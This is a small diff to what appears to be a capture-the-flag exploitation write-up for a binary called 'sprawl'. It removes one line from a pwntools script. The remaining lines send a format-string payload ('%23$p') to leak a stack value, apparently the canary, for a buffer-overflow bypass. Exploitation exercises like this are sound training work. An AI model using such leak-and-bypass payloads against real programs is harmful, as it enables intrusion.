@@ -132,7 +132,6 @@ Then as previous exercises, we will use the canary value after the 72 bytes, 8 b
 ```python
 from pwn import *
 
-elf = context.binary = ELF('./sprawl')
 p = process('./sprawl')
 
 p.sendlineafter(b'[SPRAWL] Route tag: ', b'%23$p')
